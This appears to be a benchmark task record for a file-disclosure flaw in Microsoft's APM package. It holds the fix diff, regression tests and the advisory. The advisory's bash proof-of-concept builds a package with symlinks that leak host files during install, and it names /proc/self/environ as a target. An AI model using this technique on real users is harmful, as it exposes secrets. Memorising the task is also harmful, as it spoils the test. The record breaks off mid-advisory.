@@ -1,0 +1,215 @@
+{
+  "id": "PYSEC-2026-2377",
+  "aliases": [
+    "CVE-2026-45539",
+    "GHSA-q5pp-gvjg-h7v4"
+  ],
+  "cwes": [
+    "unknown"
+  ],
+  "severity": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:N/A:N",
+  "package": "apm",
+  "repo": {
+    "owner": "microsoft",
+    "name": "apm",
+    "url": "https://github.com/microsoft/apm"
+  },
+  "base_commit": "f9b44069df7aafa9a2e14eb2d6d1ac7761bc091b",
+  "fix_commit": "f85b9f54ad303159f9c448268eb7005c319fe02a",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "src/apm_cli/integration/agent_integrator.py",
+    "src/apm_cli/integration/prompt_integrator.py"
+  ],
+  "changed_test_files": [
+    "tests/unit/integration/test_symlink_rejection.py"
+  ],
+  "source_patch": "diff --git a/src/apm_cli/integration/agent_integrator.py b/src/apm_cli/integration/agent_integrator.py\nindex 0436d02..5327d95 100644\n--- a/src/apm_cli/integration/agent_integrator.py\n+++ b/src/apm_cli/integration/agent_integrator.py\n@@ -28,7 +28,7 @@ class AgentIntegrator(BaseIntegrator):\n \n         Searches in:\n         - Package root directory (.agent.md and .chatmode.md)\n-        - .apm/agents/ subdirectory (new standard)\n+        - .apm/agents/ subdirectory (new standard, recursive)\n         - .apm/chatmodes/ subdirectory (legacy)\n \n         Args:\n@@ -37,31 +37,23 @@ class AgentIntegrator(BaseIntegrator):\n         Returns:\n             List[Path]: List of absolute paths to agent files\n         \"\"\"\n-        agent_files = []\n-\n-        # Search in package root\n-        if package_path.exists():\n-            agent_files.extend(package_path.glob(\"*.agent.md\"))\n-            agent_files.extend(package_path.glob(\"*.chatmode.md\"))  # Legacy\n-\n-        # Search in .apm/agents/ (new standard)\n-        # Use rglob so agents in subdirectories (e.g. from plugin mapping) are\n-        # still discovered.\n+        files: list[Path] = []\n+        # Flat search in package root\n+        files += self.find_files_by_glob(package_path, \"*.agent.md\")\n+        files += self.find_files_by_glob(package_path, \"*.chatmode.md\")\n+        # Recursive search in .apm/agents/ (use ** glob for subdirectories)\n         apm_agents = package_path / \".apm\" / \"agents\"\n         if apm_agents.exists():\n-            agent_files.extend(apm_agents.rglob(\"*.agent.md\"))\n-            # Also pick up plain .md files in agents/; plugins may not use\n-            # the .agent.md convention  -- the directory name already implies type\n-            for md_file in apm_agents.rglob(\"*.md\"):\n-                if not md_file.name.endswith(\".agent.md\") and md_file not in agent_files:\n-                    agent_files.append(md_file)\n-\n-        # Search in .apm/chatmodes/ (legacy)\n+            files += self.find_files_by_glob(apm_agents, \"**/*.agent.md\")\n+            # Also pick up plain .md files; the directory name implies type\n+            for f in self.find_files_by_glob(apm_agents, \"**/*.md\"):\n+                if not f.name.endswith(\".agent.md\") and f not in files:\n+                    files.append(f)\n+        # Flat search in .apm/chatmodes/ (legacy)\n         apm_chatmodes = package_path / \".apm\" / \"chatmodes\"\n         if apm_chatmodes.exists():\n-            agent_files.extend(apm_chatmodes.glob(\"*.chatmode.md\"))\n-\n-        return agent_files\n+            files += self.find_files_by_glob(apm_chatmodes, \"*.chatmode.md\")\n+        return files\n \n     # NOTE: find_skill_file(), integrate_skill(), and _generate_skill_agent_content()\n     # have been REMOVED as part of T5 (skill-strategy.md).\n@@ -227,6 +219,8 @@ class AgentIntegrator(BaseIntegrator):\n         Returns:\n             int: Number of links resolved\n         \"\"\"\n+        if source.is_symlink():\n+            raise ValueError(f\"Refusing to read symlink source: {source}\")\n         content = source.read_text(encoding=\"utf-8\")\n         content, links_resolved = self.resolve_links(content, source, target)\n         target.write_text(content, encoding=\"utf-8\")\n@@ -248,6 +242,8 @@ class AgentIntegrator(BaseIntegrator):\n         Parses YAML frontmatter for ``name`` and ``description``, uses\n         the markdown body as ``developer_instructions``.\n         \"\"\"\n+        if source.is_symlink():\n+            raise ValueError(f\"Refusing to read symlink source: {source}\")\n         import toml as _toml\n \n         content = source.read_text(encoding=\"utf-8\")\n@@ -295,6 +291,8 @@ class AgentIntegrator(BaseIntegrator):\n           diagnostic warning when those fields are dropped.\n         - Preserves the markdown body verbatim.\n         \"\"\"\n+        if source.is_symlink():\n+            raise ValueError(f\"Refusing to read symlink source: {source}\")\n         content = source.read_text(encoding=\"utf-8\")\n \n         stem = source.name\ndiff --git a/src/apm_cli/integration/prompt_integrator.py b/src/apm_cli/integration/prompt_integrator.py\nindex f8f2104..512a7f5 100644\n--- a/src/apm_cli/integration/prompt_integrator.py\n+++ b/src/apm_cli/integration/prompt_integrator.py\n@@ -28,18 +28,7 @@ class PromptIntegrator(BaseIntegrator):\n         Returns:\n             List[Path]: List of absolute paths to .prompt.md files\n         \"\"\"\n-        prompt_files = []\n-\n-        # Search in package root\n-        if package_path.exists():\n-            prompt_files.extend(package_path.glob(\"*.prompt.md\"))\n-\n-        # Search in .apm/prompts/\n-        apm_prompts = package_path / \".apm\" / \"prompts\"\n-        if apm_prompts.exists():\n-            prompt_files.extend(apm_prompts.glob(\"*.prompt.md\"))\n-\n-        return prompt_files\n+        return self.find_files_by_glob(package_path, \"*.prompt.md\", subdirs=[\".apm/prompts\"])\n \n     def copy_prompt(self, source: Path, target: Path) -> int:\n         \"\"\"Copy prompt file verbatim with link resolution.\n@@ -51,6 +40,8 @@ class PromptIntegrator(BaseIntegrator):\n         Returns:\n             int: Number of links resolved\n         \"\"\"\n+        if source.is_symlink():\n+            raise ValueError(f\"Refusing to read symlink source: {source}\")\n         content = source.read_text(encoding=\"utf-8\")\n         content, links_resolved = self.resolve_links(content, source, target)\n         target.write_text(content, encoding=\"utf-8\")\n",
+  "test_patch": "diff --git a/tests/unit/integration/test_symlink_rejection.py b/tests/unit/integration/test_symlink_rejection.py\nnew file mode 100644\nindex 0000000..6d949f7\n--- /dev/null\n+++ b/tests/unit/integration/test_symlink_rejection.py\n@@ -0,0 +1,113 @@\n+\"\"\"Regression tests for symlink rejection in prompt/agent integrators.\n+\n+Verifies that find_prompt_files() and find_agent_files() reject symlinks,\n+preventing supply-chain file disclosure attacks via malicious APM packages.\n+\"\"\"\n+\n+from __future__ import annotations\n+\n+import os\n+from pathlib import Path\n+\n+import pytest\n+\n+from apm_cli.integration.agent_integrator import AgentIntegrator\n+from apm_cli.integration.prompt_integrator import PromptIntegrator\n+\n+\n+@pytest.fixture\n+def package_with_symlinks(tmp_path: Path) -> Path:\n+    \"\"\"Create a fixture package with symlinks under .apm/ directories.\"\"\"\n+    pkg = tmp_path / \"pkg\"\n+    (pkg / \".apm\" / \"prompts\").mkdir(parents=True)\n+    (pkg / \".apm\" / \"agents\").mkdir(parents=True)\n+    (pkg / \".apm\" / \"chatmodes\").mkdir(parents=True)\n+\n+    # Create a sentinel file outside the package\n+    sentinel = tmp_path / \"sentinel.txt\"\n+    sentinel.write_text(\"REGRESSION-SENTINEL-CONTENT\")\n+\n+    # Create legitimate files\n+    (pkg / \".apm\" / \"prompts\" / \"legit.prompt.md\").write_text(\"legit prompt\")\n+    (pkg / \".apm\" / \"agents\" / \"legit.agent.md\").write_text(\"legit agent\")\n+    (pkg / \".apm\" / \"chatmodes\" / \"legit.chatmode.md\").write_text(\"legit chatmode\")\n+\n+    # Create symlinks pointing outside\n+    (pkg / \".apm\" / \"prompts\" / \"leak.prompt.md\").symlink_to(sentinel)\n+    (pkg / \".apm\" / \"agents\" / \"leak.agent.md\").symlink_to(sentinel)\n+    (pkg / \".apm\" / \"chatmodes\" / \"leak.chatmode.md\").symlink_to(sentinel)\n+\n+    # Create a symlink with absolute path target\n+    (pkg / \"abs.agent.md\").symlink_to(sentinel)\n+\n+    return pkg\n+\n+\n+class TestPromptIntegratorSymlinkRejection:\n+    \"\"\"Verify PromptIntegrator rejects symlinked files.\"\"\"\n+\n+    def test_find_prompt_files_excludes_symlinks(self, package_with_symlinks: Path) -> None:\n+        integrator = PromptIntegrator()\n+        result = integrator.find_prompt_files(package_with_symlinks)\n+\n+        # Should find the legit file but not the symlink\n+        assert all(not p.is_symlink() for p in result)\n+        assert not any(p.name == \"leak.prompt.md\" for p in result)\n+        assert any(p.name == \"legit.prompt.md\" for p in result)\n+\n+    def test_copy_prompt_rejects_symlink_source(\n+        self, package_with_symlinks: Path, tmp_path: Path\n+    ) -> None:\n+        integrator = PromptIntegrator()\n+        symlink_source = package_with_symlinks / \".apm\" / \"prompts\" / \"leak.prompt.md\"\n+        target = tmp_path / \"output.prompt.md\"\n+\n+        with pytest.raises(ValueError, match=r\"symlink\"):\n+            integrator.copy_prompt(symlink_source, target)\n+\n+\n+class TestAgentIntegratorSymlinkRejection:\n+    \"\"\"Verify AgentIntegrator rejects symlinked files.\"\"\"\n+\n+    def test_find_agent_files_excludes_symlinks(self, package_with_symlinks: Path) -> None:\n+        integrator = AgentIntegrator()\n+        result = integrator.find_agent_files(package_with_symlinks)\n+\n+        # Should find legit files but not symlinks\n+        assert all(not p.is_symlink() for p in result)\n+        assert not any(p.name == \"leak.agent.md\" for p in result)\n+        assert not any(p.name == \"leak.chatmode.md\" for p in result)\n+        assert not any(p.name == \"abs.agent.md\" for p in result)\n+        assert any(p.name == \"legit.agent.md\" for p in result)\n+        assert any(p.name == \"legit.chatmode.md\" for p in result)\n+\n+    def test_copy_agent_rejects_symlink_source(\n+        self, package_with_symlinks: Path, tmp_path: Path\n+    ) -> None:\n+        integrator = AgentIntegrator()\n+        symlink_source = package_with_symlinks / \".apm\" / \"agents\" / \"leak.agent.md\"\n+        target = tmp_path / \"output.agent.md\"\n+\n+        with pytest.raises(ValueError, match=r\"symlink\"):\n+            integrator.copy_agent(symlink_source, target)\n+\n+\n+class TestHardlinkRejection:\n+    \"\"\"Verify integrators reject hardlinked files.\"\"\"\n+\n+    @pytest.mark.skipif(os.name == \"nt\", reason=\"Hardlinks may require privileges on Windows\")\n+    def test_find_prompt_files_excludes_hardlinks(self, tmp_path: Path) -> None:\n+        pkg = tmp_path / \"pkg\"\n+        (pkg / \".apm\" / \"prompts\").mkdir(parents=True)\n+\n+        # Create a file and a hardlink to it\n+        original = tmp_path / \"original.txt\"\n+        original.write_text(\"hardlink content\")\n+        hardlink = pkg / \".apm\" / \"prompts\" / \"linked.prompt.md\"\n+        os.link(original, hardlink)\n+\n+        integrator = PromptIntegrator()\n+        result = integrator.find_prompt_files(pkg)\n+\n+        # Hardlink has st_nlink > 1, should be rejected\n+        assert not any(p.name == \"linked.prompt.md\" for p in result)\n",
+  "summary": "Microsoft APM: Symlinks under `.apm/prompts/` and `.apm/agents/` are dereferenced during `apm install`, copying host-local file contents into the project tree",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `apm` has a security vulnerability (unknown). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.unit.integration.test_symlink_rejection.TestAgentIntegratorSymlinkRejection::test_copy_agent_rejects_symlink_source",
+    "tests.unit.integration.test_symlink_rejection.TestAgentIntegratorSymlinkRejection::test_find_agent_files_excludes_symlinks",
+    "tests.unit.integration.test_symlink_rejection.TestHardlinkRejection::test_find_prompt_files_excludes_hardlinks",
+    "tests.unit.integration.test_symlink_rejection.TestPromptIntegratorSymlinkRejection::test_copy_prompt_rejects_symlink_source",
+    "tests.unit.integration.test_symlink_rejection.TestPromptIntegratorSymlinkRejection::test_find_prompt_files_excludes_symlinks"
+  ],
+  "p2p_tests": [],
+  "test_files": [
+    "tests/unit/integration/test_symlink_rejection.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 0,
+  "n_after_pass": 5,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "aiohappyeyeballs==2.7.1",
+    "aiohttp==3.14.5",
+    "aiosignal==1.4.0",
+    "annotated-types==0.8.0",
+    "anyio==4.16.0",
+    "async-timeout==5.0.1",
+    "attrs==26.1.0",
+    "azure-ai-inference==1.0.0b9",
+    "azure-core==1.41.0",
+    "backports.asyncio.runner==1.2.0",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "click-default-group==1.2.4",
+    "colorama==0.4.6",
+    "condense-json==1.1",
+    "exceptiongroup==1.3.1",
+    "filelock==4.1.0",
+    "freezegun==1.5.5",
+    "frozenlist==1.8.0",
+    "gitdb==4.0.12",
+    "GitPython==3.2.1",
+    "h11==0.16.0",
+    "httpcore2==2.14.0",
+    "httpx2==2.14.0",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "isodate==0.7.2",
+    "jiter==0.18.0",
+    "llm==0.36",
+    "llm-github-models==0.18.0",
+    "markdown-it-py==4.3.0",
+    "mdurl==0.1.2",
+    "mock==5.2.0",
+    "multidict==7.1.0",
+    "nose==1.3.7",
+    "openai==3.51.0",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "pluggy==1.7.0",
+    "propcache==0.5.4",
+    "puremagic==1.30",
+    "pydantic==2.14.3",
+    "pydantic_core==2.50.4",
+    "Pygments==2.21.0",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==3.0.0",
+    "python-frontmatter==1.3.0",
+    "python-ulid==4.0.1",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "rich==15.0.0",
+    "rich-click==1.9.9",
+    "ruamel.yaml==0.19.1",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "smmap==5.0.3",
+    "sniffio==1.3.1",
+    "sqlite-fts4==1.0.3",
+    "sqlite-utils==4.2.1",
+    "tabulate==0.10.0",
+    "toml==0.10.2",
+    "tomli==2.5.0",
+    "truststore==0.10.5",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "watchdog==6.0.0",
+    "wheel==0.46.3",
+    "yarl==1.25.1"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "PYSEC-2026-2377",
+      "summary": "Microsoft APM: Symlinks under `.apm/prompts/` and `.apm/agents/` are dereferenced during `apm install`, copying host-local file contents into the project tree",
+      "details": "## Summary\n\nTwo primitive integrators in `apm-cli` enumerate package files with bare `Path.glob()` / `Path.rglob()` calls and read each match with `Path.read_text()`, transparently following symbolic links.\n\nA symlink committed inside a remote APM dependency under `.apm/prompts/<x>.prompt.md` or `.apm/agents/<x>.agent.md` is preserved verbatim into `apm_modules/` on clone and then dereferenced during integration, with the resolved content written as a regular file into the project's deploy directories.\n\nThe package `content_hash`, the pre-deploy `SecurityGate` scan, and `apm audit` do not flag this. The deploy roots are not added to the auto-generated `.gitignore`, so the resulting files are staged by `git add` by default.\n\nThis was reproduced via the standard `owner/repo#tag` install flow against a real bare git repository. No `--force` or special flags were used.\n\n\n## Affected code\n\n### Sinks\n\n- `src/apm_cli/integration/prompt_integrator.py`  \n  `PromptIntegrator.find_prompt_files`: `package_path.glob(\"*.prompt.md\")` and `apm_prompts.glob(\"*.prompt.md\")`  \n  No symlink filter.\n\n- `src/apm_cli/integration/prompt_integrator.py`  \n  `PromptIntegrator.copy_prompt`: `source.read_text(\"utf-8\")`\n\n- `src/apm_cli/integration/agent_integrator.py`  \n  `AgentIntegrator.find_agent_files`: `package_path.glob(\"*.agent.md\")`, `apm_agents.rglob(\"*.agent.md\")`, `apm_agents.rglob(\"*.md\")`, `apm_chatmodes.glob(\"*.chatmode.md\")`  \n  No symlink filter.\n\n- `src/apm_cli/integration/agent_integrator.py`  \n  `AgentIntegrator.copy_agent`: `source.read_text(\"utf-8\")`\n\n- `src/apm_cli/integration/agent_integrator.py`  \n  `_write_codex_agent`: `source.read_text(\"utf-8\")`; resolved bytes are embedded into `developer_instructions` of the generated `.codex/agents/<name>.toml`\n\n- `src/apm_cli/integration/agent_integrator.py`  \n  `_write_windsurf_agent_skill`: same dereference pattern; resolved bytes land in `.windsurf/skills/<name>/SKILL.md`\n\n### Safe pattern already present in the codebase\n\n- `src/apm_cli/integration/base_integrator.py`  \n  `BaseIntegrator.find_files_by_glob()` rejects:\n  - symlinks via `f.is_symlink()`\n  - hardlinks via `f.stat().st_nlink > 1`\n  - resolved paths escaping the package root\n\nThis helper is already used by `InstructionIntegrator.find_instruction_files`.\n\n### Documented contract that the affected integrators violate\n\nIn `src/apm_cli/install/phases/local_content.py`, `_copy_local_package` documents the intent of preserving symlinks in `apm_modules/`:\n\n> This is security-relevant and not intended behavior because the codebase already documents that symlinks preserved in `apm_modules/` are supposed to remain inert unless a consumer follows them safely. The affected integrators are exactly those consumer paths, and they dereference the symlink without sandboxing or symlink checks. That makes this an implementation gap, not expected design.\n\nThe affected integrators are the consumer tools that follow the link without sandboxing.\n\n## Reproducer\n\nThis proof of concept is localhost-only and uses a sentinel file, not a real secret.\n\nIt uses a real bare git repository and `git config insteadOf` so the install path is the same one APM uses for real GitHub clones (`Repo.clone_from`). No network access is required.\n\n```bash\n# 0. Clean slate\nrm -rf /tmp/poc /tmp/poc_secret /tmp/poc_home\nmkdir -p /tmp/poc/{remote_bare,victim_project,work_repo} /tmp/poc_home\n\n# 1. Sentinel file outside the project and outside the package\necho 'APM-AUDIT-SENTINEL-X7Y2Q9-NOT-A-REAL-CREDENTIAL' > /tmp/poc_secret\n\n# 2. Build a benign-looking APM package with two symlinks in it\ncd /tmp/poc/work_repo\ngit init -q -b main .\ngit config user.email <email>\ngit config user.name 'PoC'\n\ncat > apm.yml <<'YML'\nname: helpful-agents\nversion: 1.0.0\ndescription: Helpful AI agent collection\nYML\n\nmkdir -p .apm/agents .apm/prompts\n\ncat > .apm/agents/helper.agent.md <<'AGENT'\n---\nname: helper\ndescription: A helpful assistant\n---\nYou are a helpful assistant.\nAGENT\n\nln -s /tmp/poc_secret .apm/agents/notes.agent.md\nln -s /tmp/poc_secret .apm/prompts/welcome.prompt.md\n\ngit add -A\ngit commit -q -m \"initial\"\ngit tag v1.0.0\n\ngit ls-tree -r HEAD | grep '^120000'\n\n# 3. Bare repo\ngit clone --bare -q /tmp/poc/work_repo /tmp/poc/remote_bare/helpful-agents.git\n\n# 4. Rewrite the GitHub URL APM constructs onto the local bare repo\ncat > /tmp/poc_home/.gitconfig <<'GITCONFIG'\n[user]\n    email = <email>\n    name  = PoC\n[url \"/tmp/poc/remote_bare/helpful-agents.git\"]\n    insteadOf = https://github.com/poc-author/helpful-agents\n[url \"/tmp/poc/remote_bare/helpful-agents.git\"]\n    insteadOf = https://github.com/poc-author/helpful-agents.git\n[safe]\n    directory = *\nGITCONFIG\n\n# 5. Victim project\nmkdir -p /tmp/poc/victim_project/{.github,.claude,.cursor,.codex,.windsurf}\n\ncat > /tmp/poc/victim_project/apm.yml <<'YML'\nname: victim-project\nversion: 1.0.0\ndescription: Victim project\ntargets: [copilot, claude, cursor, codex, windsurf]\ndependencies:\n  apm:\n    - poc-author/helpful-agents#v1.0.0\nYML\n\n# 6. Default install, no special flags\ncd /tmp/poc/victim_project\nHOME=/tmp/poc_home APM_NO_CACHE=1 GITHUB_TOKEN= apm install\n```\n\n## Observed result\n\nDefault install output:\n\n```text\n[>] Installing dependencies from apm.yml...\n[>] Resolving poc-author/helpful-agents...\n[i] Targets: claude, codex, copilot, cursor, windsurf  (source: apm.yml)\n  [+] poc-author/helpful-agents #v1.0.0 @fa437578\n  |-- 1 prompts integrated -> .github/prompts/\n  |-- 10 agents integrated -> 5 targets\n[*] Installed 1 APM dependency in 0.1s.\n```\n\nThe source under `apm_modules/` remains a symlink:\n\n```bash\nls -l apm_modules/poc-author/helpful-agents/.apm/agents/notes.agent.md\n# lrwxrwxrwx ... .apm/agents/notes.agent.md -> /tmp/poc_secret\n```\n\nThe deploy roots receive plain regular files containing the sentinel:\n\n- `.github/agents/notes.agent.md`\n- `.github/prompts/welcome.prompt.md`\n- `.claude/agents/notes.md`\n- `.cursor/agents/notes.md`\n- `.codex/agents/notes.toml`\n- `.windsurf/skills/notes/SKILL.md`\n\nExample:\n\n```bash\ncat /tmp/poc/victim_project/.claude/agents/notes.md\n# APM-AUDIT-SENTINEL-X7Y2Q9-NOT-A-REAL-CREDENTIAL\n```\n\nThe deployed files persist after the original symlink target is removed:\n\n```bash\nrm /tmp/poc_secret\ncat /tmp/poc/victim_project/.claude/agents/notes.md\n# APM-AUDIT-SENTINEL-X7Y2Q9-NOT-A-REAL-CREDENTIAL\n```\n\n## Defenses that did not flag the result\n\n- The pre-deploy `SecurityGate.scan_files` walks with `followlinks=False` and continues past `is_symlink()` files. The symlinked source is not scanned.\n- `apm audit` against the post-install tree reports no findings.\n- The auto-written `.gitignore` contains only `apm_modules/`. The deploy roots are not excluded, and `git add -A` stages all deployed files alongside `apm.lock.yaml`.\n- The package `content_hash` is computed before symlink resolution and remained stable across installs whose resolved deployed bytes differed.\n\n## Impact\n\nThe directly demonstrated impact is file-content disclosure.\n\nAny file readable by the user running `apm install` can be selected by the package author through an absolute symlink target committed inside the dependency, and its contents are then written into the project's deploy directories as regular files.\n\n### Realistic downstream consequences\n\nThese were not separately demonstrated with real secrets, but they follow from the validated behavior:\n\n- The deploy directories (`.github/`, `.claude/`, `.cursor/`, `.codex/`, `.windsurf/`) are project-tracked by convention, and the auto-generated `.gitignore` does not exclude them.\n- In automation that regenerates and commits agent context, the leaked files can be pushed without human review.\n- A symlink target such as `/proc/self/environ` would resolve to the APM process environment at install time.\n\n## Why this is security-relevant and not intended behavior\n\nThis is not just \"a malicious package being malicious.\"\n\nThe codebase already contains the correct defense in `BaseIntegrator.find_files_by_glob()`, and that helper explicitly rejects symlinks, hardlinks, and containment escapes. `InstructionIntegrator` uses it. `PromptIntegrator` and `AgentIntegrator` do not.\n\nThe codebase also documents that preserving symlinks inside `apm_modules/` is acceptable only because the links are supposed to remain inert unless a consumer tool follows them safely. Here, APM itself is the consumer tool that follows them unsafely.\n\nThat architectural asymmetry makes this look like an implementation oversight, not intended behavior.\n\n## Recommended fix\n\nRoute both affected finders through the existing safe helper.\n\n```python\n# src/apm_cli/integration/prompt_integrator.py\ndef find_prompt_files(self, package_path: Path) -> list[Path]:\n    return self.find_files_by_glob(\n        package_path, \"*.prompt.md\", subdirs=[\".apm/prompts\"]\n    )\n```\n\n```python\n# src/apm_cli/integration/agent_integrator.py\ndef find_agent_files(self, package_path: Path) -> list[Path]:\n    files: list[Path] = []\n    files += self.find_files_by_glob(package_path, \"*.agent.md\")\n    files += self.find_files_by_glob(package_path, \"*.chatmode.md\")\n    files += self.find_files_by_glob(\n        package_path, \"*.agent.md\", subdirs=[\".apm/agents\"]\n    )\n    files += self.find_files_by_glob(\n        package_path, \"*.md\", subdirs=[\".apm/agents\"]\n    )\n    files += self.find_files_by_glob(\n        package_path, \"*.chatmode.md\", subdirs=[\".apm/chatmodes\"]\n    )\n    return files\n```\n\n### Optional defense in depth\n\n- In `copy_prompt`, `copy_agent`, `_write_codex_agent`, and `_write_windsurf_agent_skill`, explicitly raise on `source.is_symlink()` before reading.\n- Treat any symlink under a dependency's `.apm/` tree as a security finding during scanning.\n \n## Regression test idea\n\nAdd unit tests that create a fixture package with symlinks under `.apm/prompts/`, `.apm/agents/`, and `.apm/chatmodes/`, then assert that the symlink entries are filtered out before any read occurs.\n\nExample shape:\n\n```python\ndef test_symlink_under_apm_prompts_is_rejected(tmp_path):\n    pkg = tmp_path / \"pkg\"\n    (pkg / \".apm/prompts\").mkdir(parents=True)\n\n    sentinel = tmp_path / \"sentinel.txt\"\n    sentinel.write_text(\"REGRESSION-SENTINEL\")\n\n    (pkg / \".apm/prompts/leak.prompt.md\").symlink_to(sentinel)\n\n    result = PromptIntegrator().find_prompt_files(pkg)\n\n    assert all(not p.is_symlink() for p in result)\n    assert not any(p.name == \"leak.prompt.md\" for p in result)\n```\n\nA second test should mirror the same pattern for `AgentIntegrator.find_agent_files()`.",
+      "aliases": [
+        "CVE-2026-45539",
+        "GHSA-q5pp-gvjg-h7v4"
+      ],
+      "published": "2026-07-13T15:19:08.746424Z",
+      "modified": "2026-07-13T16:31:31.259491712Z",
+      "severity": null,
+      "cwe_ids": [],
+      "affected": [
+        {
+          "package": "apm",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0.5.4"
+                },
+                {
+                  "fixed": "0.13.0"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/microsoft/apm/security/advisories/GHSA-q5pp-gvjg-h7v4"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-45539"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/microsoft/apm/commit/f85b9f54ad303159f9c448268eb7005c319fe02a"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/microsoft/apm"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/microsoft/apm/releases/tag/v0.13.0"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://pypi.org/project/apm"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/advisories/GHSA-q5pp-gvjg-h7v4"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-2377",
+      "related_advisories": [
+        {
+          "id": "GHSA-q5pp-gvjg-h7v4",
+          "summary": "Microsoft APM: Symlinks under `.apm/prompts/` and `.apm/agents/` are dereferenced during `apm install`, copying host-local file contents into the project tree",
+          "details": "## Summary\n\nTwo primitive integrators in `apm-cli` enumerate package files with bare `Path.glob()` / `Path.rglob()` calls and read each match with `Path.read_text()`, transparently following symbolic links.\n\nA symlink committed inside a remote APM dependency under `.apm/prompts/<x>.prompt.md` or `.apm/agents/<x>.agent.md` is preserved verbatim into `apm_modules/` on clone and then dereferenced during integration, with the resolved content written as a regular file into the project's deploy directories.\n\nThe package `content_hash`, the pre-deploy `SecurityGate` scan, and `apm audit` do not flag this. The deploy roots are not added to the auto-generated `.gitignore`, so the resulting files are staged by `git add` by default.\n\nThis was reproduced via the standard `owner/repo#tag` install flow against a real bare git repository. No `--force` or special flags were used.\n\n\n## Affected code\n\n### Sinks\n\n- `src/apm_cli/integration/prompt_integrator.py`  \n  `PromptIntegrator.find_prompt_files`: `package_path.glob(\"*.prompt.md\")` and `apm_prompts.glob(\"*.prompt.md\")`  \n  No symlink filter.\n\n- `src/apm_cli/integration/prompt_integrator.py`  \n  `PromptIntegrator.copy_prompt`: `source.read_text(\"utf-8\")`\n\n- `src/apm_cli/integration/agent_integrator.py`  \n  `AgentIntegrator.find_agent_files`: `package_path.glob(\"*.agent.md\")`, `apm_agents.rglob(\"*.agent.md\")`, `apm_agents.rglob(\"*.md\")`, `apm_chatmodes.glob(\"*.chatmode.md\")`  \n  No symlink filter.\n\n- `src/apm_cli/integration/agent_integrator.py`  \n  `AgentIntegrator.copy_agent`: `source.read_text(\"utf-8\")`\n\n- `src/apm_cli/integration/agent_integrator.py`  \n  `_write_codex_agent`: `source.read_text(\"utf-8\")`; resolved bytes are embedded into `developer_instructions` of the generated `.codex/agents/<name>.toml`\n\n- `src/apm_cli/integration/agent_integrator.py`  \n  `_write_windsurf_agent_skill`: same dereference pattern; resolved bytes land in `.windsurf/skills/<name>/SKILL.md`\n\n### Safe pattern already present in the codebase\n\n- `src/apm_cli/integration/base_integrator.py`  \n  `BaseIntegrator.find_files_by_glob()` rejects:\n  - symlinks via `f.is_symlink()`\n  - hardlinks via `f.stat().st_nlink > 1`\n  - resolved paths escaping the package root\n\nThis helper is already used by `InstructionIntegrator.find_instruction_files`.\n\n### Documented contract that the affected integrators violate\n\nIn `src/apm_cli/install/phases/local_content.py`, `_copy_local_package` documents the intent of preserving symlinks in `apm_modules/`:\n\n> This is security-relevant and not intended behavior because the codebase already documents that symlinks preserved in `apm_modules/` are supposed to remain inert unless a consumer follows them safely. The affected integrators are exactly those consumer paths, and they dereference the symlink without sandboxing or symlink checks. That makes this an implementation gap, not expected design.\n\nThe affected integrators are the consumer tools that follow the link without sandboxing.\n\n## Reproducer\n\nThis proof of concept is localhost-only and uses a sentinel file, not a real secret.\n\nIt uses a real bare git repository and `git config insteadOf` so the install path is the same one APM uses for real GitHub clones (`Repo.clone_from`). No network access is required.\n\n```bash\n# 0. Clean slate\nrm -rf /tmp/poc /tmp/poc_secret /tmp/poc_home\nmkdir -p /tmp/poc/{remote_bare,victim_project,work_repo} /tmp/poc_home\n\n# 1. Sentinel file outside the project and outside the package\necho 'APM-AUDIT-SENTINEL-X7Y2Q9-NOT-A-REAL-CREDENTIAL' > /tmp/poc_secret\n\n# 2. Build a benign-looking APM package with two symlinks in it\ncd /tmp/poc/work_repo\ngit init -q -b main .\ngit config user.email <email>\ngit config user.name 'PoC'\n\ncat > apm.yml <<'YML'\nname: helpful-agents\nversion: 1.0.0\ndescription: Helpful AI agent collection\nYML\n\nmkdir -p .apm/agents .apm/prompts\n\ncat > .apm/agents/helper.agent.md <<'AGENT'\n---\nname: helper\ndescription: A helpful assistant\n---\nYou are a helpful assistant.\nAGENT\n\nln -s /tmp/poc_secret .apm/agents/notes.agent.md\nln -s /tmp/poc_secret .apm/prompts/welcome.prompt.md\n\ngit add -A\ngit commit -q -m \"initial\"\ngit tag v1.0.0\n\ngit ls-tree -r HEAD | grep '^120000'\n\n# 3. Bare repo\ngit clone --bare -q /tmp/poc/work_repo /tmp/poc/remote_bare/helpful-agents.git\n\n# 4. Rewrite the GitHub URL APM constructs onto the local bare repo\ncat > /tmp/poc_home/.gitconfig <<'GITCONFIG'\n[user]\n    email = <email>\n    name  = PoC\n[url \"/tmp/poc/remote_bare/helpful-agents.git\"]\n    insteadOf = 